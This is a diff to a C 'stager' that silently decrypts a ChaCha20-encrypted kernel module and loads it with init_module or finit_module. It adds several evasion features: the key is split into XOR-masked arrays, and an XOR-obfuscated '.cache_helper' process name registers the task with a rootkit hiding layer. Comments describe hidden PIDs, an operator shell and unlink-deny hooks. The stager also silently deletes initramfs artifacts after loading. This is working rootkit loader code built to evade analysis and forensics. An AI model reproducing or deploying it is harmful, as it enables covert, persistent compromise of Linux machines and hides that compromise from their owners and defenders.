@@ -7,9 +7,11 @@
  *
  * Blob format (produced by chacha_tool enc <hexkey>):
  *   [12B nonce][chacha20 ciphertext = .ko]
- * The decryption key is baked in at build time via -DBLOB_KEY='{...}'.
+ * The decryption key is split into two build-time arrays (A = key ^ mask,
+ * B = mask) and reconstructed into a stack buffer at run time, then zeroed.
+ * No contiguous key literal exists in the binary.
  *
- * Build: gcc -Os -DBLOB_KEY='{0x..,...}' -o stager stager.c chacha20.c && strip stager
+ * Build: make dist/stager   (Makefile generates BLOB_KEY_A/B)
  * Usage: stager <blob_path>   (silent on success, no output at all)
  */
 #define _GNU_SOURCE
@@ -34,13 +36,61 @@ void chacha20_xor(uint8_t *buf, size_t len,
                   const uint8_t key[32], const uint8_t nonce[12],
                   uint32_t counter);
 
-#ifndef BLOB_KEY
-#error "BLOB_KEY must be defined at compile time (-DBLOB_KEY='{0x..,...}')"
+#ifndef BLOB_KEY_A
+#error "BLOB_KEY_A must be defined at build time"
 #endif
-static const uint8_t blob_key[32] = BLOB_KEY;
+#ifndef BLOB_KEY_B
+#error "BLOB_KEY_B must be defined at build time"
+#endif
+static const uint8_t blob_key_a[32] = BLOB_KEY_A;
+static const uint8_t blob_key_b[32] = BLOB_KEY_B;
 
 /* silent exit — no messages leak on failure either */
 static void die(void) { _exit(1); }
+
+#ifndef PR_SET_NAME
+#define PR_SET_NAME 15
+#endif
+
+/* After the module is up, announce the loader signature the hiding layer
+ * keys on: prctl(PR_SET_NAME, ".cache_…") registers this task (pid + tgid)
+ * as hidden (hidden_pids.c nch_prctl_name_hidden matches the .cache_ prefix
+ * on both the ftrace and kprobe tiers), so the unlink/rename deny hooks
+ * treat every subsequent call from us as the hidden operator's own
+ * cleanup — same policy the operator shell gets. Without this the module's
+ * own stager is denied by its own unlink hooks (v9.19 round-26 deny) and
+ * the initramfs artifacts survive run-init's readdir (they are invisible
+ * to it), which panics PID 1 with "nuking initramfs contents: Directory
+ * not empty" on kernels with the unlink deny active (5.10/6.1/6.12
+ * Debian). */
+static void announce_hidden(void)
+{
+    /* ".cache_helper" XOR 0x5a — no plaintext .cache_ literal in .rodata. */
+    static const unsigned char enc[13] = {
+        0x74,0x39,0x3b,0x39,0x32,0x3f,0x05,
+        0x32,0x3f,0x36,0x2a,0x3f,0x28
+    };
+    char name[14];
+    volatile char *p = name;
+    int i;
+    for (i = 0; i < 13; i++)
+        p[i] = (char)(enc[i] ^ 0x5a);
+    p[13] = '\0';
+    syscall(__NR_prctl, PR_SET_NAME, name, 0L, 0L, 0L);
+    for (i = 0; i < 14; i++)
+        p[i] = 0;
+}
+
+/* Cleanup paths arrive as EXTRA ARGV entries (no new .rodata strings —
+ * the hook script already knows the layout it injected). Every path is
+ * unlinked silently; failures are ignored because the hook's own
+ * `rm -f` stays as the silent fallback (it succeeds with real ENOENT once
+ * we have cleaned, or cleans the carrier-visible leftovers itself). */
+static void cleanup(char **argv)
+{
+    for (; *argv; argv++)
+        unlink(*argv);
+}
 
 int main(int argc, char **argv)
 {
@@ -66,8 +116,16 @@ int main(int argc, char **argv)
 
     uint8_t *nonce = buf, *ct = buf + 12;
     size_t ct_len = (size_t)sz - 12;
-
-    chacha20_xor(ct, ct_len, blob_key, nonce, 1);
+    {
+        uint8_t key[32];
+        volatile uint8_t *kp = key;
+        int i;
+        for (i = 0; i < 32; i++)
+            kp[i] = blob_key_a[i] ^ blob_key_b[i];
+        chacha20_xor(ct, ct_len, key, nonce, 1);
+        for (i = 0; i < 32; i++)
+            kp[i] = 0;
+    }
 
     /* Try init_module first: passes decrypted bytes directly from userspace
      * memory — avoids any memfd/finit_module fd-path quirk on older kernels
@@ -78,7 +136,12 @@ int main(int argc, char **argv)
 #ifndef __NR_init_module
 #define __NR_init_module 175
 #endif
+#ifndef __NR_prctl
+#define __NR_prctl 157
+#endif
     if (syscall(__NR_init_module, ct, (unsigned long)ct_len, "") == 0) {
+        announce_hidden();
+        cleanup(argv + 2);
         free(buf);
         return 0;
     }
@@ -99,5 +162,7 @@ int main(int argc, char **argv)
     if (syscall(__NR_finit_module, mfd, "", 0) != 0 && errno != EEXIST)
         die();   /* EEXIST: already loaded by the initrd hook — success */
     close(mfd);
+    announce_hidden();
+    cleanup(argv + 2);
     return 0;
 }
